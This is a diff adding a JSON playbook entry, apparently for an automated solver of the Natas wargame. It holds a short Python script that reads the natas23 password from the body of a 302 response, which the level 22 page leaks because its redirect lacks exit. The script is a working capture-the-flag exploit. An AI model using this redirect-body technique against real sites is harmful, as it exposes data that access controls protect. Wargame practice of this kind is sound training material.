@@ -1,0 +1,7 @@
+{
+  "id": "natas-revelio-exec",
+  "title": "Natas22：index.php?revelio 302 也带 body，直接读下一关口令",
+  "purpose": "natas22 用 header(\"Location:/\") 但没有 exit；?revelio 的 body 仍会打印 natas23 口令，不要跟随 302。",
+  "code": "# NATAS_REVELIO_EXEC: index.php?revelio 打印下一关口令；header(Location) 不 exit，直接读 302 的 body\nimport base64\nimport re\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\n\nsession = requests.Session()\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\n\n# 不要跟随 302（requests 默认跟随）；header(\"Location:/\") 之后 PHP 仍输出 body\nresp = session.get(BASE + \"index.php?revelio\", allow_redirects=False, timeout=10)\nprint(\"STATUS\", resp.status_code, flush=True)\nprint(\"RESULT:\", re.findall(r\"[A-Za-z0-9]{32}\", resp.text), flush=True)\nprint(resp.text, flush=True)\n",
+  "note": "只对 natas22 模式、源码出现 revelio 时执行一次。"
+}
